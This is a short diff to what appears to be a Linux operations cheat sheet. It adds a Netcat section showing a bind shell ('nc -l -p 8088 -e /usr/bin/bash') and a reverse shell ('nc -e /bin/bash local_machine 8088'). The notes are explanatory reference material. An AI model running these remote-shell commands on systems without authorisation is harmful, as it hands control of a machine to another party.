@@ -51,3 +51,17 @@ common operations and commands
     ip netns add net0
     ip netns exec net0 bash
     ```
+* **Netcat(nc)命令**：
+    ```
+    1、Creating a shell
+       Remote machine:
+         nc -l -p 8088 -e /usr/bin/bash
+       Local machine:
+         nc remote_machine 8088
+
+    2、Creating a reverse shell
+       Local machine:
+         nc -l -p 8088
+       Remote machine:
+         nc -e /bin/bash local_machine 8088
+    ```
